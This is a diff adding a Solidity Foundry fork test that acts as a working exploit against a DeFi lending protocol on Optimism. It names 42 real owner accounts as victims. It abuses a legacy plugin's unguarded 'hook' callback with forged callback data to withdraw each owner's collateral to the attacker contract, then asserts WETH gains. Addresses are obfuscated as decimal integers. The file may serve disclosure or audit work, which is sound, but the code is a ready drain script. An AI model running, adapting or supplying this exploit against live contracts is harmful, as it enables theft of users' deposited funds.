@@ -1,0 +1,145 @@
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.20;
+
+interface Vm {
+    function createSelectFork(string calldata urlOrAlias, uint256 blockNumber) external returns (uint256);
+    function envString(string calldata name) external view returns (string memory);
+    function prank(address msgSender) external;
+}
+interface IERC20 {
+    function balanceOf(address) external view returns (uint256);
+    function transfer(address,uint256) external returns (bool);
+}
+interface IMarket is IERC20 {
+    function penaltyRate() external view returns (uint256);
+    function allowance(address owner, address spender) external view returns (uint256);
+    function previewRedeem(uint256 shares) external view returns (uint256);
+    function previewWithdraw(uint256 assets) external view returns (uint256);
+    function maxWithdraw(address owner) external view returns (uint256);
+    function asset() external view returns (address);
+}
+interface IAuditor {
+    function accountLiquidity(address account, address marketToSimulate, uint256 withdrawAmount) external view returns (uint256 sumCollateral, uint256 sumDebtPlusEffects);
+}
+interface IExaPluginLegacy {
+    function hook(address sender, uint256 amount0Out, uint256 amount1Out, bytes calldata data) external;
+}
+struct VelodromeCallbackData { uint256 maturity; address borrower; uint256 positionAssets; address collateralMarket; uint256 collateralAssets; uint24 fee; }
+struct Row { address owner; address market; address plugin; uint256 maturity; }
+
+contract ExaCardAllVictimsTest {
+    Vm constant vm = Vm(address(uint160(uint256(keccak256("hevm cheat code")))));
+    address constant USDC = address(uint160(63788808578771163140093381709195891473148018565));
+    address constant COLLECTOR = address(uint160(333697903102547998325121874739209950158121267141));
+    address constant WETH = address(uint160(376793390874373408599387495934666716005045108742));
+    address constant OP = address(uint160(376793390874373408599387495934666716005045108802));
+    address constant WSTETH = address(uint160(178109236114417012736133540761321244559035420347));
+    address constant USDC_MARKET = address(uint160(600307157432574112426660374516170251756652177595));
+    address constant AUDITOR = address(uint160(997427174738792612345859710135452223398940181118));
+    event RowResult(uint256 indexed i, address owner, address market, uint256 assets);
+    event Totals(uint256 wethGain, uint256 opGain, uint256 wstethGain, uint256 calls);
+
+    function _drain(Row memory r) internal returns (uint256 assets, address asset) {
+        IMarket m = IMarket(r.market);
+        uint256 cap = m.allowance(r.owner, r.plugin);
+        uint256 bal = m.balanceOf(r.owner);
+        if (bal < cap) cap = bal;
+        if (cap == 0) return (0, address(0));
+        assets = m.previewRedeem(cap);
+        (uint256 c0, uint256 d0) = IAuditor(AUDITOR).accountLiquidity(r.owner, r.market, 0);
+        (uint256 c1, uint256 d1) = IAuditor(AUDITOR).accountLiquidity(r.owner, r.market, 1e18);
+        if (c0 <= d0) {
+            assets = 0;
+        } else {
+            uint256 delta = d1 - d0;
+            if (delta > 0) {
+                uint256 maxLiq = (c0 - d0) * 1e18 / delta;
+                if (assets > maxLiq) assets = maxLiq;
+            }
+        }
+        uint256 mw = m.maxWithdraw(r.owner);
+        if (assets > mw) assets = mw;
+        require(assets > 0, "zero assets");
+        require(m.previewWithdraw(assets) <= cap, "share rounding exceeds allowance");
+        asset = m.asset();
+        uint256 beforeBal = IERC20(asset).balanceOf(address(this));
+        uint256 maxRepay = 1;
+        if (r.maturity <= block.timestamp) {
+            maxRepay = 1 + ((block.timestamp - r.maturity) * IMarket(USDC_MARKET).penaltyRate()) / 1e18;
+        }
+        IExaPluginLegacy(r.plugin).hook(
+            r.plugin, maxRepay, 0,
+            abi.encode(VelodromeCallbackData({maturity: r.maturity, borrower: r.owner, positionAssets: 1, collateralMarket: r.market, collateralAssets: assets, fee: 0}))
+        );
+        require(IERC20(asset).balanceOf(address(this)) - beforeBal == assets, "asset delta mismatch");
+    }
+
+    function testDrainAllEligibleAtPin() public {
+        vm.createSelectFork(vm.envString("OPTIMISM_RPC"), 161502241);
+        Row[] memory rows = new Row[](42);
+        rows[0] = Row({owner: address(uint160(35715013012298442166792067356897644132008444985)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1809561600});
+        rows[1] = Row({owner: address(uint160(61068567793577827110051522873371596741743799231)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1768435200});
+        rows[2] = Row({owner: address(uint160(93383018091124797938082394328635337804641278234)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1756339200});
+        rows[3] = Row({owner: address(uint160(131211019834093757054377752296556663474387375060)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1780531200});
+        rows[4] = Row({owner: address(uint160(267336438190320982715881203937256315019017647563)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1799884800});
+        rows[5] = Row({owner: address(uint160(335393088792283096763226692517564045466572501093)), market: address(uint160(197923452009938274092667857733501329022576382783)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1766016000});
+        rows[6] = Row({owner: address(uint160(335393088792283096763226692517564045466572501093)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1766016000});
+        rows[7] = Row({owner: address(uint160(357801703776831740685047530562714361279760150641)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1799884800});
+        rows[8] = Row({owner: address(uint160(358661757821252091522599420705909490078436130642)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1809561600});
+        rows[9] = Row({owner: address(uint160(492746432467951145519884806915366562318922524854)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1799884800});
+        rows[10] = Row({owner: address(uint160(550215600496814941338072380007399988284488517129)), market: address(uint160(937359222121769031403050283058197061222679367387)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1799884800});
+        rows[11] = Row({owner: address(uint160(550346321861205688331686861953970078583980547279)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1804723200});
+        rows[12] = Row({owner: address(uint160(554507608300956166293386345095047967354939635430)), market: address(uint160(937359222121769031403050283058197061222679367387)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1802304000});
+        rows[13] = Row({owner: address(uint160(554507608300956166293386345095047967354939635430)), market: address(uint160(937359222121769031403050283058197061222679367387)), plugin: address(uint160(1089757080969495441912584249411120687631011008898)), maturity: 1802304000});
+        rows[14] = Row({owner: address(uint160(554507608300956166293386345095047967354939635430)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1802304000});
+        rows[15] = Row({owner: address(uint160(609206303511283729443666705294932052990046079731)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1790208000});
+        rows[16] = Row({owner: address(uint160(677672354076624086932809270417981326346536827830)), market: address(uint160(937359222121769031403050283058197061222679367387)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1799884800});
+        rows[17] = Row({owner: address(uint160(677672354076624086932809270417981326346536827830)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1799884800});
+        rows[18] = Row({owner: address(uint160(687994680200493572178186459472545174175115946659)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1804723200});
+        rows[19] = Row({owner: address(uint160(697513102593095259026567309869994086364211034600)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1811980800});
+        rows[20] = Row({owner: address(uint160(748513944443639678153150068582197625800603750452)), market: address(uint160(937359222121769031403050283058197061222679367387)), plugin: address(uint160(1089757080969495441912584249411120687631011008898)), maturity: 1744243200});
+        rows[21] = Row({owner: address(uint160(748513944443639678153150068582197625800603750452)), market: address(uint160(937359222121769031403050283058197061222679367387)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1744243200});
+        rows[22] = Row({owner: address(uint160(748513944443639678153150068582197625800603750452)), market: address(uint160(197923452009938274092667857733501329022576382783)), plugin: address(uint160(1089757080969495441912584249411120687631011008898)), maturity: 1744243200});
+        rows[23] = Row({owner: address(uint160(748513944443639678153150068582197625800603750452)), market: address(uint160(197923452009938274092667857733501329022576382783)), plugin: address(uint160(883020398862139100224155107565060627640029586726)), maturity: 1744243200});
+        rows[24] = Row({owner: address(uint160(748513944443639678153150068582197625800603750452)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1744243200});
+        rows[25] = Row({owner: address(uint160(748513944443639678153150068582197625800603750452)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(883020398862139100224155107565060627640029586726)), maturity: 1744243200});
+        rows[26] = Row({owner: address(uint160(749320564826864260958936425656836637995516078210)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1778112000});
+        rows[27] = Row({owner: address(uint160(781841585456478443483276703297468319725116132096)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1749081600});
+        rows[28] = Row({owner: address(uint160(802469587197975472329747407779807187066653177544)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1785369600});
+        rows[29] = Row({owner: address(uint160(813725412338079197346959210663899297383619002923)), market: address(uint160(197923452009938274092667857733501329022576382783)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1799884800});
+        rows[30] = Row({owner: address(uint160(858874385934090810067597706536583250207722228120)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1807142400});
+        rows[31] = Row({owner: address(uint160(923098621676903583088143892373857571296890108204)), market: address(uint160(937359222121769031403050283058197061222679367387)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1758758400});
+        rows[32] = Row({owner: address(uint160(987013402220847850538313219999908809545330988860)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1799884800});
+        rows[33] = Row({owner: address(uint160(1030422024006817017227731826468225591309190949212)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1780531200});
+        rows[34] = Row({owner: address(uint160(1049585998395433867749423267602458347929072054148)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1799884800});
+        rows[35] = Row({owner: address(uint160(1188036225069205802859812046109122183723586923691)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1802304000});
+        rows[36] = Row({owner: address(uint160(1197819761194159707893038103907791992431022468280)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1799884800});
+        rows[37] = Row({owner: address(uint160(1209242800002970824725952183070391664550938802350)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1799884800});
+        rows[38] = Row({owner: address(uint160(1257614437242453933587993192279439221356627505816)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1802304000});
+        rows[39] = Row({owner: address(uint160(1279978643245837080583098722219396002634551002999)), market: address(uint160(937359222121769031403050283058197061222679367387)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1809561600});
+        rows[40] = Row({owner: address(uint160(1335953431496233850101753606333560348968771769888)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1802304000});
+        rows[41] = Row({owner: address(uint160(1457963121498050787684861677239793273766371566217)), market: address(uint160(1123696919118583195564517686715455231145652897775)), plugin: address(uint160(859395090007341666031369276635400763113080350527)), maturity: 1799884800});
+        address[3] memory plugins = [address(uint160(859395090007341666031369276635400763113080350527)), address(uint160(1089757080969495441912584249411120687631011008898)), address(uint160(883020398862139100224155107565060627640029586726))];
+        for (uint256 j=0;j<3;j++) {
+            vm.prank(COLLECTOR);
+            IERC20(USDC).transfer(plugins[j], 100000);
+        }
+        uint256 wethBefore = IERC20(WETH).balanceOf(address(this));
+        uint256 opBefore = IERC20(OP).balanceOf(address(this));
+        uint256 wstBefore = IERC20(WSTETH).balanceOf(address(this));
+        uint256 calls = 0;
+        for (uint256 i=0;i<rows.length;i++) {
+            (uint256 assets, ) = _drain(rows[i]);
+            if (assets > 0) {
+                emit RowResult(i, rows[i].owner, rows[i].market, assets);
+                calls++;
+            }
+        }
+        uint256 wethGain = IERC20(WETH).balanceOf(address(this)) - wethBefore;
+        uint256 opGain = IERC20(OP).balanceOf(address(this)) - opBefore;
+        uint256 wstGain = IERC20(WSTETH).balanceOf(address(this)) - wstBefore;
+        emit Totals(wethGain, opGain, wstGain, calls);
+        require(calls > 0, "no successful calls");
+        require(wethGain > 0, "no WETH gain");
+    }
+}
